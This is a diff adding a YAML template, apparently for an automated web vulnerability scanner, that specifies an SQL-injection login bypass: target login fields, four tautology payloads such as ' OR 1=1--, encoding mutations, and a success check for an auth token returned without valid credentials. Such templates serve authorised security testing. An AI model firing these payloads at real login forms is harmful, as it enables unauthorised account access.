@@ -1,0 +1,26 @@
+id: sqli-login-tautology
+vuln_class: sqli
+title: Auth bypass via SQL tautology in a login field
+tech_signature:
+  surface: [login, auth, signin, session]
+  backend: [sql, sqlite, mysql, postgres, mariadb, mssql]
+injection_points:
+  - {in: json-body, field: "email|username|user|login|identifier"}
+  - {in: form-field, field: "email|username|user|login"}
+payloads:
+  - "' OR 1=1--"
+  - "' OR '1'='1"
+  - "admin'--"
+  - "') OR ('1'='1"
+mutations: [url-encode, comment-variant, case-toggle]
+oracle:
+  type: auth-state-change
+  signal: "authenticated response (auth token / 200 on a protected route) returned without valid credentials"
+  detect: {token_in_body: true, status_in: [200]}
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+  - {corpus: payloadsallthethings, ref: "SQL Injection/Intruder/Auth_Bypass.txt"}
+  - {corpus: generic-technique, ref: "login tautology class"}
